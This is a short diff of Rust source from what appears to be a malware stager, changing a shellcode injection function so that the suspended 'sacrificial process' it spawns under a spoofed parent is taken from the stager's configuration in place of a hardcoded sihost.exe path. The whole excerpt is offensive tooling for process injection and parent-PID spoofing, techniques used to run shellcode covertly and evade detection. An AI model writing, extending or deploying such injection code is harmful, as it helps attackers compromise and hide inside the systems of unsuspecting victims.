@@ -87,7 +87,8 @@ pub fn inject(parent_pid: u32, shellcode: &[u8]) -> Result<(), String> {
         let mut pi: PROCESS_INFORMATION = std::mem::zeroed();
 
         // ── Step 5: Spawn sacrificial process (suspended, spoofed parent) ─────
-        let mut target_path = to_wide_null("C:\\Windows\\System32\\sihost.exe");
+        let target_str = unsafe { crate::config::STAGER_CONFIG.inject_target() }.to_owned();
+        let mut target_path = to_wide_null(&target_str);
         let flags = CREATE_SUSPENDED.0 | EXTENDED_STARTUPINFO_PRESENT.0;
 
         if fn_create_process(
